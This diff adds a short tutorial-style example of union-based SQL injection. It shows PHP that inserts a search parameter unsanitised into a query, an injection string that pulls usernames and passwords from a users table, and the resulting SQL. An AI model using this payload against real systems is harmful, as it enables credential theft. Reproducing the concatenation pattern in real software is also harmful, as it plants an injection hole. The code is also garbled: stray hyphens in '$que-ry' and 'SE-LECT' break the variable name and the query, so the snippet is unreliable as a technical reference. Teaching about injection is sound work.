@@ -1,0 +1,11 @@
+## Example 2: Data extraction with union-based SQL injection - The following is the vulnerable code:
+
+1.$search = $_GET['search'];
+2.$que-ry = "SELECT id, name, description FROM products WHERE name LIKE '%$search%'";
+3.$result = mysqli_query($conn, $query);
+
+## Attack scenario: The attacker modifies the search parameter:
+1.search=' UNION SELECT user_id, username, password FROM users --
+
+## The following is the resulting SQL query:
+1.SE-LECT id, name, description FROM products WHERE name LIKE '%' UNION SELECT user_id, username, password FROM users --'%'
